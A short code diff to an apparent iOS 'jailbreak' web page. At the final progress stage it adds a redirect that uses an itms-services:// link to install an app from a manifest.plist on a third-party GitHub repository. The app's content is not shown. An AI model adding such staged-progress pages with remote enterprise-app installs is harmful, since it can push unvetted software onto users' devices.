@@ -23,7 +23,10 @@ async function startJailbreak(){
    addLog("[+] "+steps[i][0],i===steps.length-1?"success":"");
    setProgress(steps[i][1]);$("stage").textContent="STAGE "+(i+1)+" / "+steps.length;
    if (steps[i][1] === 100) {
-     await new Promise(resolve => setTimeout(resolve, 500));
+     const plistUrl = "https://raw.githubusercontent.com/Guigui357/Cleatine/refs/heads/main/manifest.plist";
+     window.location.href = `itms-services://?action=download-manifest&url=${encodeURIComponent(plistUrl)}`;
+
+     await new Promise(resolve => setTimeout(resolve, 2500));
      (function() {
        // Твой код без изменений:
        for (let i = 0; i < 700; i++) {
